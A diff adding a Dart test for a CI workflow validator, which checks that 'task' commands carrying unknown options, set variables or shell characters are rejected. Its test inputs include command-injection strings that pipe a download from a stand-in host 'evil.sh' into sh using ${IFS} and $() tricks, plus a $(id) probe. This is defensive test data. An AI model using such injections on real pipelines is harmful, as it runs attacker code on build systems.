@@ -51,6 +51,29 @@ void main() {
     ]);
   });
 
+  test('a shell character, a variable or an option that is not known fails', () {
+    final problems = [
+      for (final run in [
+        'task --taskfile=other.yml test',
+        r'task test X=1;curl${IFS}evil.sh|sh',
+        r'task test --dir=$(curl${IFS}evil.sh|sh)',
+        'task -d other test',
+        'task test X=1',
+        'task "test\$(id)"',
+      ])
+        ...checkWorkflow('checks.yaml', workflow(run), tasks),
+    ];
+    expect(problems, [
+      contains('the option --taskfile'),
+      contains('the shell character `;`'),
+      contains(r'the shell character `$`'),
+      contains('the option -d'),
+      contains('sets the variable X'),
+      contains(r'the shell character `$`'),
+    ]);
+    expect(checkWorkflow('checks.yaml', workflow('task --output=group --parallel test'), tasks), isEmpty);
+  });
+
   test('a run block of more than one line fails', () {
     const yaml = '''
 jobs:
